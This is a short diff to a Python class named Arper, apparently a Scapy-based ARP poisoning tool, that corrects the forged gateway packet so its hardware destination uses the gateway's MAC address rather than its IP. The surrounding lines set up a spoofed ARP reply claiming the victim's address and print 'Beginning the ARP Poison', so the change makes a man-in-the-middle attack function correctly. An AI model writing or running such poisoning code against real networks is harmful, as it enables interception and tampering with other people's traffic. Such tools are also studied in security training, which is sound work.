@@ -50,7 +50,7 @@ class	Arper:
 		poison_gateway.op = 2
 		poison_gateway.psrc = self.victim
 		poison_gateway.pdst = self.gateway
-		poison_gateway.hwdst = self.gateway
+		poison_gateway.hwdst = self.gatewaymac
 		print(poison_gateway.summary())
 		print("-"*30)
 		print(f"Beginning the ARP Poison. [CTRL-C to stop]")
